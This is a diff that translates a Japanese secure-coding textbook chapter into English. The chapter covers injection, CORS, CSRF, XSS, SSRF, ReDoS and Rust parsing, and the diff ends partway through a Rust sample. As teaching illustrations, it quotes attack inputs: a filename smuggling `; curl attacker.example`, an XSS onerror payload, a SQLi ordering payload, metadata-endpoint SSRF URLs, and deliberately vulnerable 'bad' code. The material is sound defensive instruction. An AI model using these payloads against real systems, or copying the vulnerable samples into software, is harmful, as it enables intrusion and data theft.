@@ -1,44 +1,42 @@
 ---
-title: 第5章 Web・API・モダンセキュアコーディング実践
-description: データと命令の分離によるインジェクション根絶（SQLi・動的識別子・OS コマンド・SSTI）、ブラウザと HTTP の防御線（SOP・CORS・CSRF・XSS・Trusted Types・Strict-CSP・SRI）、API の堅牢性（Mass Assignment・SSRF・DNS リバインディング・ReDoS・レート制限・冪等性）、Rust コアによる型・メモリ安全の検証器化と他言語への移植、AI 6 大アンチパターンを解説する。
-lang: ja
+title: Chapter 5. Web, API, and Modern Secure Coding Practices
+description: Eradicating injections by separating data from instructions (SQLi, dynamic identifiers, OS commands, SSTI), browser and HTTP defenses (SOP, CORS, CSRF, XSS, Trusted Types, Strict-CSP, SRI), API robustness (mass assignment, SSRF, DNS rebinding, ReDoS, rate limits, idempotency), turning Rust types and memory safety into deterministic verifiers (plus TypeScript/Go equivalents), and the six common AI coding anti-patterns.
+lang: en
 author: Sorane Security Architecture Working Group
 date: "2027-01-01"
 status: published
 ---
 
-# 第5章 Web・API・モダンセキュアコーディング実践
+# Chapter 5. Web, API, and Modern Secure Coding Practices
 
 :::lead
-第 I 部で[信頼境界]{.index term="信頼境界" sort="しんらいきょうかい"}・データ・トークン・クラウド基盤の構造を固めたら、次はいよいよ「実際のコード」で脆弱性クラスを封じ込める段階です。「気をつけて書けば安全になる」は人間にとっても AI にとっても最悪の戦略です。本章では、Web・HTTP・API の基礎原理から Rust による型とメモリ安全までを貫き、**危険なコードを書いた瞬間にコンパイラや自動テストが赤く落ちる「構造的防御」** を学びます。
+With trust boundaries, data lifecycle, tokens, and cloud isolation locked down in Part I, it is time to seal vulnerability classes inside actual code. Telling humans—or AI agents—to "be careful" is the weakest possible defense. This chapter spans web, HTTP, API security, and memory-safe Rust engineering so **dangerous code fails loudly at compile time or in automated tests.**
 :::
 
-## 5.1 事故シナリオ：「とりあえず通った」Web API とパーサが 1 日で崩れるまで
+## 5.1 Incident Scenario: How "Good Enough to Ship" Broke in One Day
 
-ある開発チームが、顧客企業が提出した XML / JSON 形式の申請データを一覧表示し、指定した Webhook URL へ処理結果を通知する管理ポータルを開発していました。どの実装も機能テストでは気持ちよく通っており、コードレビューでも「まあ読みやすいし、納期も近いから出そう」と判断されたものばかりでした。
+A team built a customer portal that listed submitted XML/JSON applications and posted status notifications to customer-configured Webhook URLs. Every feature passed functional QA and looked readable enough in review.
 
-ところが公開に向けて動き出すと、現場でよくある小さな妥協が連鎖し始めます。まず一覧画面に「並び替えカラムをユーザーが選べるようにしてほしい」という要望が入り、SQL のプレースホルダはカラム名に使えないため、`${sortBy}` をそのままテンプレート文字列で埋め込みました。次にローカル開発のフロントエンドから API が弾かれたため、[CORS]{.index term="CORS" sort="cors"} の設定でリクエストの `Origin` ヘッダをそのまま反射させ、`Access-Control-Allow-Credentials: true` を有効化してその場をしのぎます。
+Under deadline pressure, six ordinary shortcuts slipped in:
+- Users asked to sort the application table by column; because SQL placeholders cannot bind identifiers, `${sortBy}` went straight into a template string.
+- Local frontend dev hit a [CORS]{.index term="CORS" sort="cors"} error, so the API reflected the incoming `Origin` header alongside `Access-Control-Allow-Credentials: true`.
+- To render bold titles and line breaks cleanly, one React component used `dangerouslySetInnerHTML`.
+- Webhook URL checks settled for `url.startsWith("https://")`.
+- Email validation pasted in an AI-suggested regular expression verbatim.
+- Because the XML count field came from an internal feed, the Rust worker called `.unwrap()`.
 
-画面表示では「申請書タイトルの太字や改行をきれいに見せたい」というデザイン要望に応えて React の `dangerouslySetInnerHTML` を 1 箇所だけ使い、Webhook 通知機能では「`https://` で始まっていれば大丈夫だろう」と `startsWith("https://")` だけで URL を検査しました。メールアドレス検証には AI が提案してくれた正規表現をそのまま貼り付け、XML の件数パース処理では「形式が決まっている内部連携データだから」と Rust 側で `.unwrap()` を書いてしまいます。
+Within 24 hours of launch, all six exploded simultaneously: `sortBy` leaked the database ([[term:sqli]]); a malicious page read authenticated JSON responses from an admin's browser via reflected CORS; a crafted title triggered [[term:xss]]; a Webhook redirect hit the cloud metadata API ([[term:ssrf]]); a malicious email string pinned CPU via [[term:redos]]; and one deeply nested XML panicked the Rust worker. None were exotic zero-days—**every single one would have been caught automatically before merge by strong types, safe wrappers, and a handful of negative tests.**
 
-そして本番公開の翌日、これらが一斉に火を噴きました。一覧 API の `sortBy` 経由でデータベースの中身が抜かれ（[[term:sqli]]）、悪意あるサイトを踏んだ管理者のブラウザから反射 CORS 経由で認証付きレスポンスが読み取られ、細工された文書タイトルで [[term:xss]] が発火します。さらに Webhook のリダイレクトから内部メタデータ API へ到達され（[[term:ssrf]]）、細工されたメールアドレス文字列で CPU が張り付き（[[term:redos]]）、深くネストした XML 1 通で Rust ワーカープロセスがパニック停止しました。
+## 5.2 The Root of Every Injection: Separating Data From Instructions
 
-ここに並んだ欠陥は、決して「奇抜なゼロデイ攻撃」ではありません。**一つ一つが「動いたから次へ行こう」という日常的な実装判断から生まれる定番の落とし穴**であり、しかも言語の型・安全なラッパー・数個の負例テストがあればマージ前に 100% 機械的に止められたものばかりです。
+Newcomers often feel overwhelmed by injection names—[[term:sqli]], OS command injection, LDAP injection, SSTI, header injection, and even [[term:prompt-injection]] (Chapter 9). Stop memorizing them separately. **They are all one bug: concatenating untrusted *data* directly into a downstream interpreter's *instructions*.** Quotes, semicolons, or `<script>` tags stop being passive strings and start steering the SQL engine, shell, HTML parser, template engine, or LLM.
 
-## 5.2 すべてのインジェクションの本質 — 「データと命令の分離」
+### SQL Injection and the Dynamic-Identifier Trap
 
-Web セキュリティを学び始めると、[[term:sqli]]、OS コマンドインジェクション、LDAP インジェクション、サーバサイドテンプレートインジェクション（SSTI）、ヘッダインジェクション、さらには第 9 章で扱う [[term:prompt-injection]] まで、次々と新しい名前が登場して圧倒されます。しかし、これらを別々の暗記科目として覚える必要はありません。**本質はすべてたった 1 つ、「外部から受け取った『データ』を、次の処理系の『命令（構文）』と混ぜて組み立ててしまったこと」** に集約されます。
-
-私たちが「名前」や「並び順」のつもりで文字列結合を使ってしまうと、次の処理系（SQL エンジン、シェル、HTML パーサ、テンプレートエンジン、LLM）は、どこまでが開発者の書いた命令でどこからがユーザーの入力なのかを区別できません。その結果、データの中に混ぜ込まれた引用符やセミコロン、`<script>` タグが「新しい命令」として昇格してしまうのです。
-
-### SQL インジェクションと「動的識別子」の落とし穴
-
-現在では多くのエンジニアが「`WHERE email = '${email}'` と書いてはいけない、プレースホルダを使うべきだ」と知っています。それでも現場で [[term:sqli]] がなくならない最大の理由の 1 つが、**`ORDER BY` のカラム名や昇順・降順（`ASC`/`DESC`）、テーブル名といった「値ではなく識別子」** を動的に扱いたい場面です。SQL のプレースホルダ（`?` や `$1`）は値にしか使えないため、ここで開発者や AI がつい文字列結合に戻ってしまいます。
-
-まず、よくある危険なコードを見てみましょう。
+Most engineers already know not to write `WHERE email = '${email}'`. Yet [[term:sqli]] persists because **placeholders (`?`, `$1`) bind values—not identifiers** such as `ORDER BY` column names, sort directions (`ASC`/`DESC`), or table names.
 
 ```ts title="bad/list-docs.ts"
-// NG: 危険: 値だけでなく識別子（sortBy / dir）をテンプレート文字列で直接埋め込んでいる
+// BAD: interpolates untrusted identifiers directly into SQL syntax
 export async function listDocs(db: D1Database, tenantId: string, sortBy: string, dir: string) {
   const sql = `
     SELECT id, title, updated_at
@@ -51,12 +49,10 @@ export async function listDocs(db: D1Database, tenantId: string, sortBy: string,
 }
 ```
 
-攻撃者が `sortBy` に `CASE WHEN (SELECT 1 FROM users WHERE role='admin') THEN title ELSE id END` や DB 方言に応じた遅延式を送り込めば、`tenant_id` をプレースホルダで守っていても SQL 構文そのものが書き換えられてしまいます。
-
-これを構造的に防ぐ方法は、「危険な文字を削る（ブラックリスト）」ことではありません。「**許可された識別子の集合（ホワイトリスト / `Map`）を定義し、外部文字列そのものを SQL に一切入れず、プログラム側が持つ定数文字列へ変換する**」ことです。
+Never try to strip "bad characters." Instead, **map untrusted input through an explicit allowlist (`Map`) and interpolate only hardcoded constants:**
 
 ```ts title="good/list-docs.ts"
-// OK: 安全: 入力文字列はマップのキー参照にのみ使い、SQL には定数文字列だけを渡す
+// GOOD: input only performs a Map lookup; only constant literals reach SQL
 const SORT_COLUMNS = new Map<string, string>([
   ["title", "title"],
   ["updated_at", "updated_at"],
@@ -90,53 +86,43 @@ export async function listDocs(
 }
 ```
 
-この書き方なら、ユーザーや AI がどんな文字列を送り込んでも、`SORT_COLUMNS.get()` を通り抜けた `column` は 100% ソースコード内の固定文字列 3 種類のいずれかになります。データと命令の境界が完全に守られているため、攻撃者が SQL 構文を操る余地は物理的にゼロになります。
+### OS Commands and Templates
 
-### OS コマンドとテンプレートの分離
+Apply the same boundary when shelling out for PDF rendering or image resizing. ``exec(`convert ${filename} out.png`)`` invokes `/bin/sh -c`, turning `; curl attacker.example` into remote code execution. Always call argument-array APIs (`execFile` or Rust's `Command::new("convert").arg(path)`), place `--` before user paths so leading hyphens cannot become flags, and normalize paths. Likewise, never compile user input as a template source string (SSTI)—pass data strictly into fixed templates.
 
-まったく同じ原理が、PDF 変換や画像リサイズで外部プロセスを呼ぶときにも成り立ちます。``exec(`convert ${filename} out.png`)`` のようにシェル（`/bin/sh -c`）を経由する関数を呼ぶと、ファイル名に `; curl attacker.example` が入った瞬間に任意コマンドが実行されます。必ず `execFile` や Rust の `std::process::Command::new("convert").arg(path)` のように**シェルを介さず引数配列で渡す API** を使い、さらにファイル名が `-`（ハイフン）から始まってオプション扱いされないよう `--` 区切りとパス正規化を組み合わせます。同様に、メール本文や HTML の生成でも、ユーザー入力をテンプレートソース文字列としてコンパイルする（SSTI）のではなく、必ず「固定テンプレート＋データ変数」として分離します。
+## 5.3 Browser and HTTP Defenses: Origin, SOP, CORS, CSRF, XSS, and Strict-CSP
 
-## 5.3 ブラウザと HTTP の防御線：Origin・SOP・CORS・CSRF・XSS・Strict-CSP
-
-バックエンドのインジェクションを抑えても、ブラウザをまたぐ HTTP 通信の仕組みを誤解したまま設計すると、利用者のブラウザそのものが攻撃の踏み台になります。ここでは実務で混同されがちな 4 つの概念を一本の線でつないで整理します。
-
-:::{note} 攻撃の仕組み: XSS・CSRF・CORS・SOP を 1 枚の地図で整理する
-ブラウザの基本防御が **SOP（同一生成元ポリシー）** です。別サイト（異なるオリジン）の画面や応答を勝手に読ませない壁として働きます。**CORS** はサーバが「このオリジンになら応答を読ませてよい」と例外を開く許可証です。**CSRF** は「Cookie が自動送信される性質」を悪用し、別サイトから意図しない更新リクエストを送りつける攻撃で、応答を読めなくても実行できてしまいます。**XSS** は正規サイトの中に攻撃者の JavaScript をねじ込む攻撃で、[SOP]{.index term="SOP (同一生成元ポリシー)" sort="sop"} の内側から実行されるため画面操作やデータ奪取を自在に行えます。
+:::{note} How the Attack Works: XSS, CSRF, CORS, and SOP on One Map
+The **Same-Origin Policy (SOP)** is the browser's baseline wall preventing one origin from reading another origin's responses. **CORS** is a server header relaxing that wall selectively. **CSRF** abuses automatically attached cookies to submit state-changing requests from another site—it works even without reading the response. **XSS** injects attacker JavaScript *inside* the genuine origin, bypassing [SOP]{.index term="SOP (Same-Origin Policy)" sort="sop"} completely to drive actions as the victim.
 :::
 
-### 同一生成元ポリシー（SOP）と CORS の致命的な誤解
+### Same-Origin Policy (SOP) and Two Fatal CORS Myths
 
-Web ブラウザのセキュリティを支える最大の土台が **[[term:sop]]** です。Origin とは「スキーム（`https`）＋ホスト（`app.example.com`）＋ポート（`443`）」の 3 つ組であり、ブラウザは原則として「ある Origin 上のスクリプトが、別 Origin のレスポンスを勝手に読み取ること」を遮断しています。この壁があるからこそ、利用者が同じブラウザで銀行サイトと怪しいニュースサイトを同時に開いていても、ニュースサイト上のスクリプトが銀行の残高を盗み読めずに済むのです。
+An origin is the tuple `(scheme, host, port)`. **[[term:sop]]** stops a sketchy news site from reading your banking tab. When a separate SPA (`app.example.com`) calls an API (`api.example.com`), **[[term:cors]]** selectively relaxes read restrictions.
 
-ところが開発中にフロントエンド（`https://app.example.com`）と API（`https://api.example.com`）を分けると、ブラウザがこの壁を発動してリクエストをブロックします。そこで登場するのが、例外的にクロスオリジン読み取りを許可する **[[term:cors]]** です。
+Two myths wreck real deployments:
+1. **"CORS protects my API."** It does not. CORS governs *browser reads only*; `curl` and attacker servers ignore CORS entirely.
+2. **Reflecting the `Origin` header with `Access-Control-Allow-Credentials: true`.** That destroys SOP completely, letting *any* website send credentialed requests and read the JSON responses.
 
-ここで驚くほど多くのエンジニアが踏む罠が 2 つあります。1 つ目は **「CORS が設定されているから認証・認可はいらない」という誤解**です。CORS はあくまで「ブラウザに読み取りを許すかどうか」の指示にすぎず、`curl` や攻撃者のサーバから直接叩く API リクエストを一切止められません。2 つ目は、開発中のエラーを消すために **`Access-Control-Allow-Origin` にリクエストの `Origin` ヘッダをそのままオウム返しし、さらに `Access-Control-Allow-Credentials: true` を付けてしまう**設定ミスです。これをやると、「Cookie 付きの認証リクエストを世界中どの悪意あるサイトからでも送れて、結果の JSON まで丸ごと盗み読める」状態になり、SOP の防御が完全に破壊されます。
+Prefer serving your SPA behind a same-origin [BFF]{.index term="BFF (Backend for Frontend)" sort="bff"} (Chapter 3) so CORS disappears. When cross-origin reads are unavoidable, match `Origin` against an exact allowlist (`ALLOWED_ORIGINS.has(origin)`), omit headers on mismatch, and never allow `null` or substring checks (`evil-example.com` passes `includes("example.com")`).
 
-CORS を安全に運用する鉄則は、(1) そもそも第 3 章の [BFF]{.index term="BFF (Backend for Frontend)" sort="bff"} のように同一オリジン構成にして CORS を不要にすること、(2) どうしても必要な場合は `Origin` を完全一致の許可リスト（`ALLOWED_ORIGINS.has(origin)`）と照合し、一致しない場合はヘッダ自体を返さないこと、(3) `null` オリジンや緩い部分一致（`origin.includes("example.com")` — `evil-example.com` が素通りします）を絶対に許可しないことです。
+### CSRF: Three-Layer Defense for Cookie Sessions
 
-### CSRF：Cookie の自動送信を突く攻撃と 3 層防御
+Because browsers attach cookies automatically, cookie-authenticated APIs must layer three **[[term:csrf]]** defenses: (1) `SameSite=Lax` (or `Strict` on admin consoles), (2) verify browser-enforced **`Sec-Fetch-Site` (`same-origin`) and `Origin` headers** on all state-changing methods (`POST`/`PUT`/`PATCH`/`DELETE`), and (3) add per-session CSRF tokens in custom headers where appropriate. Never mutate state on `GET`.
 
-第 3 章で、ブラウザにはトークンを持たせず `HttpOnly` / `Secure` / `SameSite=Lax` の Cookie でセッションを維持するのが王道だと述べました。その Cookie 方式で必ずセットで理解すべき攻撃が **[[term:csrf]]** です。ブラウザは「宛先サイトの Cookie を自動的に添付する」性質があるため、利用者が業務 SaaS にログインしたまま悪意あるサイトを訪れ、そこから `https://app.example.com/api/transfer` 宛ての隠しフォームを自動送信させられると、サーバ側からは正規の Cookie 付きリクエストに見えてしまいます。
-
-現代の [CSRF]{.index term="CSRF" sort="csrf"} 防御は、単一の仕組みに頼らず次の 3 層を重ねます。第 1 に Cookie へ `SameSite=Lax`（管理画面など厳格な領域は `Strict`）を付与してクロスサイト POST の自動送信を止めること。第 2 に状態変更リクエスト（`POST`/`PUT`/`PATCH`/`DELETE`）で、ブラウザが改ざん不能なヘッダとして付与する **`Sec-Fetch-Site`（`same-origin` を要求）および `Origin` ヘッダの一致検証**を行うこと。第 3 に、必要に応じてセッションに紐づく予測不能な CSRF トークン（シンクロナイザー・トークン）をカスタムヘッダで送らせることです。また、`GET` リクエストでデータの作成・更新・削除を行う設計はキャッシュやプリフェッチ、CSRF の温床になるため厳禁です。
-
-### XSS の構造的根絶：DOM シンク排除・Trusted Types・Strict-CSP・SRI
-
-**[[term:xss]]** は「データであるはずの文字列が、ブラウザで HTML や JavaScript として解釈・実行される」脆弱性です。一度 [XSS]{.index term="XSS (Cross-Site Scripting)" sort="xss"} が成立すると、Cookie の窃取こそ `HttpOnly` で防げても、攻撃者のスクリプトは被害者のブラウザ内で被害者本人の権限としてあらゆる API を呼び出せるため、第 3 章の BFF や [DPoP]{.index term="DPoP (RFC 9449)" sort="dpop"} すら乗り越えられてしまいます。
-
-よくある危険なパターンは次のような記述です。
+### Eliminating XSS Structurally: Safe DOM Sinks, Trusted Types, Strict-CSP, and SRI
 
 ```ts title="bad/ui.ts"
-// NG: 危険: タイトルに <img src=x onerror=...> が混入した瞬間に任意 JS が実行される
+// BAD: <img src=x onerror=...> executes JavaScript immediately
 export function renderTitle(container: HTMLElement, title: string): void {
   container.innerHTML = `<p>${title}</p>`;
 }
 ```
 
-これを「危険なタグを正規表現で置換する」といった小手先で直そうとしてはいけません。属性値の引用符抜けやイベントハンドラ、Unicode 表現など、HTML パーサの抜け穴は常に人間の想像を上回ります。王道の対策は、**文字列を HTML として解釈する危険な DOM シンク（`innerHTML` / `outerHTML` / `document.write` / `dangerouslySetInnerHTML` / `eval` / `new Function`）をリンタで全面禁止し、`textContent` や `replaceChildren()` に固定する**ことです。
+Ban raw HTML sinks (`innerHTML`, `outerHTML`, `document.write`, `dangerouslySetInnerHTML`, `eval`, `new Function`) via linter rules and default to `textContent` / `replaceChildren()`:
 
 ```ts title="good/ui.ts"
-// OK: 安全: textContent 経由なら入力文字列は常に純粋テキストとして描画される
+// GOOD: textContent always renders pure text
 export function renderTitle(container: HTMLElement, title: string): void {
   const paragraph = document.createElement("p");
   paragraph.textContent = title;
@@ -144,28 +130,25 @@ export function renderTitle(container: HTMLElement, title: string): void {
 }
 ```
 
-どうしてもリッチテキスト（Markdown 変換結果など）を HTML として描く必要がある場合は、実績あるサニタイザ（DOMPurify 等）の厳格許可リスト設定を単一のヘルパ関数に集約し、さらにブラウザ層で次の 3 つの防御線を重ねます。
+When rich HTML (such as rendered Markdown) is truly required, centralize a strict allowlist sanitizer (e.g., DOMPurify) behind one helper and reinforce it at the browser layer:
+1. **[[term:strict-csp]]**: strip `unsafe-inline` and `unsafe-eval`, allowing scripts only via cryptographic `nonce` or hash.
+2. **[[term:trusted-types]]**: enforce `require-trusted-types-for 'script'` so raw string assignments to DOM sinks throw runtime type errors.
+3. **SHA-384 [[term:sri]]**: pin cryptographic hashes on JS/CSS assets to reject CDN tampering.
 
-1. **[[term:strict-csp]]**: レスポンスヘッダで `unsafe-inline` と `unsafe-eval` を排除し、暗号論的 `nonce` またはハッシュで許可したスクリプトしか実行できなくします。仮にどこかに DOM 操作のバグが残っても、注入されたインラインスクリプトはブラウザが拒否します。
-2. **[[term:trusted-types]]**: CSP に `require-trusted-types-for 'script'` を加えることで、万一 `innerHTML` に生文字列が代入された瞬間にブラウザが型エラーを投げて実行を止めます。
-3. **SHA-384 [[term:sri]]**: 配信する JS/CSS アセットにハッシュ属性を付け、配信経路や CDN 側でのファイル改ざんをブラウザが検知・拒否できるようにします。
-
-:::{note} 実務の現実解: レガシー SPA や外部タグがある場合の段階導入
-既存の Web サービスに決済ウィジェット・解析タグ・チャットツール等のサードパーティ JS が組み込まれている場合、初日から全画面へ厳格な Strict-CSP と Trusted Types を適用すると画面が壊れやすくなります。現場では、(1) まず **`Content-Security-Policy-Report-Only`** で違反ログを観測し、(2) 被害の大きい **認証・決済・管理画面から先行して強制（Enforce）** し、(3) 必須の外部ウィジェットは別オリジンの **`sandbox` 属性付き `iframe`** へ隔離する、という段階導入が現実的です（危険な DOM シンクの ESLint 禁止は初日から全画面へ適用できます）。
+:::{note} Operational Reality: Phasing Strict-CSP Into Legacy Apps
+When third-party payment widgets, analytics tags, or chat scripts make day-one strict CSP risky: (1) deploy **`Content-Security-Policy-Report-Only`** first to map violations; (2) enforce strict policies on **auth, billing, and admin pages first**; and (3) isolate essential third-party widgets inside **`sandbox`-restricted cross-origin `iframe`s** (while banning dangerous DOM sinks via ESLint everywhere from day one).
 :::
 
-## 5.4 API の堅牢性設計：入力正規化・Mass Assignment・SSRF・ReDoS・レート制限と冪等性
+## 5.4 API Robustness: Path Confinement, Mass Assignment, SSRF, ReDoS, Rate Limits, and Idempotency
 
-Web 画面だけでなく、バックエンド API やバッチ連携にも典型的な事故パターンがいくつもあります。
+### Path Confinement
 
-### パス隔離と入力正規化
-
-ユーザー指定のファイル名や相対パスを使ってストレージやローカル FS に触る場合、`userPath.replace("../", "")` のような置換では `....//` や URL エンコード、NULL バイト混入で容易にすり抜けられます。必ず正規化後の絶対パスをベースディレクトリと比較し、境界外への脱出を拒否します。
+Stripping `../` with `replace` fails against `....//`, URL encoding, and null bytes. Resolve to absolute paths and check the trailing separator:
 
 ```ts title="good/path-guard.ts"
 import { resolve, sep } from "node:path";
 
-/** ベースディレクトリ外への脱出（パストラバーサル）を構造的に防止 */
+/** Structurally prevents path traversal outside baseDir */
 export function confinePath(baseDir: string, userRelativePath: string): string {
   if (userRelativePath.includes("\0")) {
     throw new BadRequestError("null byte is forbidden");
@@ -179,20 +162,18 @@ export function confinePath(baseDir: string, userRelativePath: string): string {
 }
 ```
 
-この最後の比較で `base + sep`（末尾の `/` や `\`）まで含めているのが非常に大事な急所です。もし `target.startsWith(base)` だけだと、`/var/data` というベースディレクトリに対して `/var/data-secret/keys.txt` が素通りしてしまうからです。なお、シンボリックリンクが混在し得る環境では `realpath` による解決後の確認も行います。
+Checking `${base}${sep}` prevents `/var/data-secret/keys.txt` from matching `/var/data`. When symlinks may exist, resolve `realpath` before checking.
 
-### Mass Assignment：リクエスト JSON の丸ごと代入を防ぐ
+### Mass Assignment
 
-モダンな ORM やフレームワークで極めて起きやすいのが **[[term:mass-assignment]]** です。プロフィール更新 API で「`await db.user.update({ where: { id }, data: req.body })` と書けばコードが 3 行で済んで便利！」という誘惑に負けると、攻撃者は通常の `{ "displayName": "Alice" }` に `{ "role": "admin", "tenantId": "victim" }` を 1 行足すだけで自分自身を管理者へ昇格させてしまいます。
+Passing raw `req.body` into an ORM update (`data: req.body`) enables **[[term:mass-assignment]]**: attackers tack `"role": "admin"` or `"tenantId": "victim"` onto an ordinary profile edit. Parse *every* input through a strict allowlist DTO schema (e.g., Zod, Serde `deny_unknown_fields`) omitting internal fields entirely.
 
-対策は明快で、**外部入力は必ず「許可されたフィールドだけを持つ厳格スキーマ（Zod / Serde `deny_unknown_fields` 等）」でパースし、内部状態や権限に関わるカラムをスキーマから物理的に除外する**ことです。
+### SSRF and DNS Rebinding
 
-### SSRF と DNS リバインディング：Webhook・プレビュー機能の落とし穴
-
-第 4 章でもインフラ側の[多層防御]{.index term="多層防御" sort="たそうぼうぎょ"}（[[term:egress-control]]）を解説しましたが、アプリ側でも外部 URL を取得する処理では徹底した検証が必要です。`rawUrl.startsWith("https://")` だけでは、`https://user:pass@169.254.169.254/`、`http://[::ffff:127.0.0.1]/`（IPv6 射影 IPv4 アドレス）、あるいは `https://allowed.example.com/redirect?to=http://169.254.169.254/` のリダイレクト悪用をまったく防げません。
+Checking `rawUrl.startsWith("https://")` ignores `https://user:pass@169.254.169.254/`, IPv6-mapped IPv4 (`http://[::ffff:127.0.0.1]/`), and open redirects.
 
 ```ts title="good/url-guard.ts"
-/** 許可ホストかつ https のみ通す（固定宛先連携向け SSRF ガード） */
+/** Allowlist guard for fixed external HTTPS integrations */
 export function assertAllowedHttpsUrl(rawUrl: string, allowedHosts: ReadonlySet<string>): URL {
   const parsed = new URL(rawUrl);
   if (parsed.protocol !== "https:") {
@@ -208,42 +189,32 @@ export function assertAllowedHttpsUrl(rawUrl: string, allowedHosts: ReadonlySet<
 }
 ```
 
-もし Webhook のように**任意の外部顧客ホスト**へ接続させる必要がある場合は、上記に加えて **[[term:dns-rebinding]]** への備えが欠かせません。ホスト名を一度 DNS 解決してプライベート IP でないと確認した直後に、HTTP クライアントがもう一度 DNS を引いて短い TTL 後の `127.0.0.1` へ接続してしまう手口です。これを防ぐには、(1) ループバック・プライベート IPv4/IPv6・リンクローカル（`169.254.0.0/16`）・IPv6 射影アドレスを拒否し、(2) **検証した IP アドレスへそのまま接続をピン留め**（Host ヘッダと TLS SNI だけ元のホスト名を維持）し、(3) リダイレクトを原則無効化するかホップごとに同じ検証をやり直す設計にします。
+When connecting to arbitrary customer Webhook hosts, also defeat **[[term:dns-rebinding]]**: reject loopback, private IPv4/IPv6, link-local (`169.254.0.0/16`), and IPv6-mapped addresses; **pin the outbound connection directly to the validated IP** (preserving `Host` and TLS SNI); and disable redirects (or re-validate every hop).
 
-### ReDoS：正規表現 1 行による CPU 枯渇
+### ReDoS
 
-生成 AI は入力チェックで `(a+)+$` や `^([a-zA-Z0-9._-]+)+@` のような**入れ子量指定子を含む正規表現**を平気で生成します。バックトラック型の正規表現エンジン（JavaScript 標準 `RegExp` 等）は、末尾に 1 文字だけマッチしない文字を付けた短い文字列を受け取ると、指数時間（`O(2^n)`）の探索に陥り、たった 1 リクエストでイベントループや CPU を数分間ロックさせます（**[[term:redos]]**）。
+AI loves generating nested quantifiers like `(a+)+$` or `^([a-zA-Z0-9._-]+)+@`. On backtracking engines (e.g., standard JS `RegExp`), a short mismatching suffix triggers exponential `O(2^n)` CPU lockups (**[[term:redos]]**). Cap input length first, prefer linear-time `O(n)` engines (Rust `regex`, RE2), and scan JS regexes statically in CI.
 
-ユーザー入力に正規表現を適用する原則は、第 1 に**入力長の上限を最初に弾くこと**、第 2 に**Rust の `regex` クレートや RE2 など線形時間（`O(n)`）保証のエンジンを使うこと**、第 3 に JS 標準 `RegExp` を使わざるを得ない場合は入れ子量指定子・後方参照を禁止し、静的解析ルールで CI 検査することです。
-
-:::{note} 攻撃の仕組み: SSRF・DNS リバインディング・ReDoS はどう悪用されるか
-**SSRF** は「外部 URL を取得する機能」に `http://169.254.169.254` 等を渡して、本来外から届かない社内網やクラウド認証情報へサーバ自身からアクセスさせる手口です。**DNS リバインディング**はその検査をすり抜ける技で、1 回目の DNS 確認では安全な公開 IP を返し、数ミリ秒後の実接続時には内部 IP へ切り替えます。**ReDoS** は正規表現のバックトラックが入力長に対して指数関数的に膨らむ弱点を突き、たった数十バイトの文字列で CPU を 100% 張り付かせる DoS 攻撃です。
+:::{note} How the Attack Works: SSRF, DNS Rebinding, and ReDoS
+**SSRF** tricks a server into calling internal networks or metadata endpoints (`169.254.169.254`). **DNS rebinding** evades naive validation by returning a public IP during inspection and swapping to an internal IP milliseconds later via a short TTL. **ReDoS** exploits catastrophic regex backtracking so a few dozen bytes pin CPU at 100%.
 :::
 
-### レート制限・冪等性・安全なエラー設計
+### Rate Limits, Idempotency, and Safe Errors
 
-API の公開面では、認証前のエンドポイント（ログイン・パスワードリセット・共有リンク）だけでなく認証後も、利用者単位・テナント単位・IP 単位でのレート制限を設け、コストの重い処理（PDF 変換や LLM 呼び出し）には厳しめのバジェットを設定します。また、決済・契約確定・承認・ジョブ起票などの状態変更 API では、通信タイムアウトやクライアントの自動リトライで二重実行が起きないよう **`Idempotency-Key` ヘッダによる [[term:idempotency]]** を設計します。
+Enforce rate limits per IP, user, and tenant—with tight budgets on expensive routes (PDF conversion, LLM calls). Protect state-changing endpoints (payments, approvals, job submission) against double execution using **`Idempotency-Key` ([[term:idempotency]])**. Never leak stack traces, SQL errors, internal hostnames, or library versions in HTTP responses—return an opaque correlation ID and brief error code while logging details securely.
 
-そして見落としがちなのが**エラー応答の設計**です。スタックトレース、SQL エラー文、内部ホスト名、使用ライブラリのバージョンをそのまま HTTP レスポンスで返せば、攻撃者に「無料の偵察レポート」を渡しているのと同じです。利用者へ返すのは「不透明な相関 ID（Correlation ID）＋簡潔なエラーコード・案内文」にとどめ、詳細情報はアクセス制限された構造化ログ側へだけ記録します。
+## 5.5 Type Systems and Memory Safety as Verifiers (Rust Core & Equivalents)
 
-## 5.5 型システムとメモリ安全を「最強の検証器」にする（Rust コアと他言語への移植）
-
-非信頼文書（XML / PDF / ZIP / JSON）の解析や署名検証のように、攻撃者が最も細工された入力をぶつけてくるコア処理は、メモリ安全言語（本書では Rust を標準例として採用）で実装するのが王道です。Rust の最大の強みは実行速度だけでなく、**コンパイラとリンタ自体を「最強の決定的検証器」にできる**点にあります。
-
-### Before：AI がプロトタイプで書きがちな Rust
+Parse untrusted inputs (XML, PDF, ZIP, JSON) and verify signatures inside memory-safe languages such as Rust, where the **compiler itself acts as a deterministic verifier**:
 
 ```rust title="bad/parse.rs"
-// NG: 危険: 非信頼入力に対して unwrap() と通常の比較 `==` を使用
+// BAD: panics on malformed input and compares secrets with non-constant-time `==`
 pub fn verify_and_parse(expected_token: &[u8], provided: &[u8], input: &str) -> usize {
-    assert!(expected_token == provided); // タイミング差 + 不正時にパニック停止
-    let count: usize = input.trim().parse().unwrap(); // 想定外文字列でクラッシュ
+    assert!(expected_token == provided);
+    let count: usize = input.trim().parse().unwrap();
     count
 }
 ```
-
-このコードは正常なテストデータを渡せば 100% 通りますが、1 バイトでも不正なデータや非数字が届けばプロセスごとパニック停止します。さらに `==` は先頭から不一致を見つけた瞬間に `false` を返すため、応答時間の微細な差から秘密トークンを 1 バイトずつ推測されるタイミング攻撃の余地を残します。
-
-### After：コンパイラ属性・定数時間比較・Sans-IO・5 項目上限パーサ
 
 ```rust title="good/parse.rs"
 #![forbid(unsafe_code)]
@@ -255,7 +226,7 @@ use zeroize::Zeroizing;
 pub const MAX_INPUT_BYTES: usize = 16 * 1024 * 1024;
 pub const MAX_NESTING_DEPTH: usize = 128;
 
-/// 秘密トークンを定数時間で照合し、スコープ終了時にメモリからゼロ化する
+/// Constant-time secret check with memory wiped on drop
 pub fn verify_token(expected: &[u8], provided: &[u8]) -> bool {
     let secret = Zeroizing::new(expected.to_vec());
     if secret.len() != provided.len() {
@@ -264,7 +235,7 @@ pub fn verify_token(expected: &[u8], provided: &[u8]) -> bool {
     secret.as_slice().ct_eq(provided).into()
 }
 
-/// 外部時計を読まず、検証時刻 `now` を呼び出し側から注入する（Sans-IO）
+/// Sans-IO clock check: caller injects `now`
